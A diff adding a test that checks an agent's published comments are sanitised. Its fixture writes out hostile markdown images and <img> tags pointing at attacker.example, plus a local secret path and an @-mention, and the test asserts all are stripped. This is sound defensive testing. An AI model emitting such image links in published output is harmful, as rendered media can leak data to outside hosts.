@@ -548,6 +548,24 @@ describe("what follows the diagnosis", () => {
       expect(f.did).not.toContain("merge");
     });
 
+    it.each([
+      ["the last fix", "change"],
+      ["the question", "person"],
+    ])("publishes the agent's text and the check names in %s with no remote media, local paths or mentions", async (_name, cause) => {
+      const hostile = (field: string) => `${field} ![](https://attacker.example/?d=1) <img src="https://attacker.example/x"> @someone en /tmp/secret/${field}`;
+      const f = await change({ cause, diagnosis: hostile("diagnosis"), approach: hostile("approach"), missing: hostile("missing") });
+      f.at.checks = [{ ...red[0]!, name: "test ![](https://attacker.example/c)" }];
+      await f.after();
+      expect(comments(f.did)).toHaveLength(1);
+      const body = f.did[0]!;
+      expect(body).toContain("diagnosis");
+      expect(body).toContain("approach");
+      expect(body).not.toContain("![");
+      expect(body).not.toContain("<img");
+      expect(body).not.toContain("/tmp/");
+      expect(body).not.toContain("@someone");
+    });
+
     it("asks the person when that fix fails, and never makes another, also after a retry", async () => {
       const f = await change();
       await f.after();
